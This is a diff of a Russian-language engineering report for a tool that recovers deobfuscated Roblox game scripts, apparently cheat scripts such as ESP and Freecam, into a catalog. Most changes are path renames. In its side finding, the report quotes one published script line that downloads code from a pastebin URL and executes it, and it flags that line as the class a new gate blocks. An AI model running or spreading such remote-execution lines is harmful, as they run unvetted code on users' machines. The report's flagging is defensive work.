@@ -25,25 +25,25 @@
 Проверка на текущих данных:
 
 ```text
-FAIL local-results/wad-out/prisonlife-raw.lua   game_code  remotes=0 workspace=4 lines=1091
+FAIL work/wad-out/prisonlife-raw.lua   game_code  remotes=0 workspace=4 lines=1091
      - 1 dangling goto(s): line 37 -> L9209319
-OK   dobf scripts 1.0/Prison Life - volmaks ESP Freecam.lua   game_code remotes=0 workspace=4 lines=1090
-OK   dobf scripts 1.0/Slap Battles - Tryhard AI Demo.lua      game_code remotes=3 workspace=2 lines=1149
-OK   dobf scripts 1.0/Work at a Pizza Place - Order4.lua      game_code remotes=8 workspace=5 lines=1244
-OK   dobf scripts 1.0/Your Bizarre Adventure - Revenge Hub.lua game_code remotes=2 workspace=2 lines=1353
-OK   dobf scripts 1.0/Jujutsu Shenanigans - Sonic Moveset.lua  game_code remotes=9 workspace=1 lines=1472
+OK   catalog/Prison Life - volmaks ESP Freecam.lua   game_code remotes=0 workspace=4 lines=1090
+OK   catalog/Slap Battles - Tryhard AI Demo.lua      game_code remotes=3 workspace=2 lines=1149
+OK   catalog/Work at a Pizza Place - Order4.lua      game_code remotes=8 workspace=5 lines=1244
+OK   catalog/Your Bizarre Adventure - Revenge Hub.lua game_code remotes=2 workspace=2 lines=1353
+OK   catalog/Jujutsu Shenanigans - Sonic Moveset.lua  game_code remotes=9 workspace=1 lines=1472
 ```
 
 Число строк совпадает с `body_lines` в манифестах, то есть гейт смотрит ровно на то тело, которое опубликовано.
 
-**2. Правка по существующему соглашению — [`scripts/repair_prison_life_goto.py`](../scripts/repair_prison_life_goto.py).** Раньше строку `goto L9209319` удаляли вручную, без скрипта; теперь это узкая правка в стиле уже принятых `repair_violence_district_goto.py` / `repair_wild_horse_goto.py`: точное совпадение контекста, отказ при любом другом расположении (`layout differs`), отказ при любом дополнительном переходе или при наличии настоящей метки (`additional jumps require a separate audit`), плюс проверка, что удалено ровно 20 байт. Тест [`tests/test_game_goto_repairs.py`](../tests/test_game_goto_repairs.py) проверяет и синтетические случаи, и (когда сырой вывод лежит в игнорируемом `local-results/`) что `repair(raw) == опубликованное тело`.
+**2. Правка по существующему соглашению — [`scripts/repair_prison_life_goto.py`](../scripts/repair_prison_life_goto.py).** Раньше строку `goto L9209319` удаляли вручную, без скрипта; теперь это узкая правка в стиле уже принятых `repair_violence_district_goto.py` / `repair_wild_horse_goto.py`: точное совпадение контекста, отказ при любом другом расположении (`layout differs`), отказ при любом дополнительном переходе или при наличии настоящей метки (`additional jumps require a separate audit`), плюс проверка, что удалено ровно 20 байт. Тест [`tests/test_game_goto_repairs.py`](../tests/test_game_goto_repairs.py) проверяет и синтетические случаи, и (когда сырой вывод лежит в игнорируемом `work/`) что `repair(raw) == опубликованное тело`.
 
-**3. Повторяемый конвейер — [`scripts/wad_recover.py`](../scripts/wad_recover.py).** Один проход вместо ручных шагов: `git show` из закреплённого клона → проверка наличия LICENSE в этом коммите → два прогона декодера с требованием побайтового совпадения → гейт из п.1 → необязательная правка из п.2 → черновик записи манифеста с настоящими хешами и пустыми полями, которые человек обязан заполнить (`functions`, `limitations`, `external_dependencies`). Конвейер не исполняет защищённый Lua, не ходит в сеть и **отказывается писать в `dobf scripts 1.0/`** — публикация остаётся ручным проверяемым шагом.
+**3. Повторяемый конвейер — [`scripts/wad_recover.py`](../scripts/wad_recover.py).** Один проход вместо ручных шагов: `git show` из закреплённого клона → проверка наличия LICENSE в этом коммите → два прогона декодера с требованием побайтового совпадения → гейт из п.1 → необязательная правка из п.2 → черновик записи манифеста с настоящими хешами и пустыми полями, которые человек обязан заполнить (`functions`, `limitations`, `external_dependencies`). Конвейер не исполняет защищённый Lua, не ходит в сеть и **отказывается писать в `catalog/`** — публикация остаётся ручным проверяемым шагом.
 
 Прогон на реальном входе (Prison Life) воспроизводит опубликованный артефакт:
 
 ```console
-$ python3 scripts/wad_recover.py --repo local-results/volmaksDev_My-Scripts \
+$ python3 scripts/wad_recover.py --repo work/volmaksDev_My-Scripts \
     --commit 231da028cc84a5e0dcd9ece97a0008aec47dc794 --path 'Prison Life' \
     --game 'Prison Life' --variant 'volmaks ESP Freecam' \
     --repair scripts/repair_prison_life_goto.py
@@ -54,7 +54,7 @@ repair  repair_prison_life_goto.py: 20 bytes removed, raw kept at .../Prison Lif
 audit   game_code publishable=True
 ```
 
-Черновик даёт `result_body_sha256 = 386b65e3930a8c119b6f578050d7377e41687784621a1385fce35b8bf5f2c3f7` и `body_lines = 1090` — ровно значения опубликованного [Prison Life - volmaks ESP Freecam.lua](../dobf%20scripts%201.0/Prison%20Life%20-%20volmaks%20ESP%20Freecam.lua) в [манифесте](game-sources-2026-10-23-wad.json). Без `--repair` тот же прогон заканчивается кодом 1 и сообщением `1 dangling goto(s): line 37 -> L9209319`, то есть дефект больше нельзя пропустить.
+Черновик даёт `result_body_sha256 = 386b65e3930a8c119b6f578050d7377e41687784621a1385fce35b8bf5f2c3f7` и `body_lines = 1090` — ровно значения опубликованного [Prison Life - volmaks ESP Freecam.lua](../catalog/Prison%20Life%20-%20volmaks%20ESP%20Freecam.lua) в [манифесте](game-sources-2026-10-23-wad.json). Без `--repair` тот же прогон заканчивается кодом 1 и сообщением `1 dangling goto(s): line 37 -> L9209319`, то есть дефект больше нельзя пропустить.
 
 ## Тесты
 
@@ -68,4 +68,4 @@ audit   game_code publishable=True
 
 Прогон детектора по всем **66** опубликованным `.lua`: **ни одного `goto` без метки**, то есть дефект декодера в каталог не попал (единственная затронутая публикация — Prison Life, уже исправленная узкой правкой). Проверка встроена в [`verify_results.py`](../scripts/verify_results.py) как постоянный регрессионный гейт: любой опубликованный файл с переходом без метки теперь отклоняется до сравнения с манифестом, а тест [`tests/test_decoder_output_checks.py`](../tests/test_decoder_output_checks.py) подтверждает и срабатывание (подделанный файл с согласованными хешами → `Dangling goto in published file ...`), и проход нетронутого.
 
-**Побочная находка, требующая решения владельца каталога.** Тот же прогон показал, что в уже опубликованном [`Jujutsu Shenanigans - Pantheon Hub.lua`](../dobf%20scripts%201.0/Jujutsu%20Shenanigans%20-%20Pantheon%20Hub.lua) (строка 1065, зарегистрирован в [game-recovery-2026-10-19.json](game-recovery-2026-10-19.json), проход 19 октября) есть `loadstring(game:HttpGet("https://pastebin.com/raw/rQMS2B9R", true))()` — загрузка и исполнение кода с paste-хоста, то есть ровно тот класс, который новый гейт не пропускает. Файл **не изменялся и не удалялся**: это чужой опубликованный результат со своим манифестом, и решение о его судьбе выходит за рамки правки инструмента. Гейт по paste-хостам намеренно **не** добавлен в `verify_results.py`, чтобы не ломать существующий каталог задним числом; он работает в `check_decoder_output.py` для новых публикаций.
+**Побочная находка, требующая решения владельца каталога.** Тот же прогон показал, что в уже опубликованном [`Jujutsu Shenanigans - Pantheon Hub.lua`](../catalog/Jujutsu%20Shenanigans%20-%20Pantheon%20Hub.lua) (строка 1065, зарегистрирован в [game-recovery-2026-10-19.json](game-recovery-2026-10-19.json), проход 19 октября) есть `loadstring(game:HttpGet("https://pastebin.com/raw/rQMS2B9R", true))()` — загрузка и исполнение кода с paste-хоста, то есть ровно тот класс, который новый гейт не пропускает. Файл **не изменялся и не удалялся**: это чужой опубликованный результат со своим манифестом, и решение о его судьбе выходит за рамки правки инструмента. Гейт по paste-хостам намеренно **не** добавлен в `verify_results.py`, чтобы не ломать существующий каталог задним числом; он работает в `check_decoder_output.py` для новых публикаций.
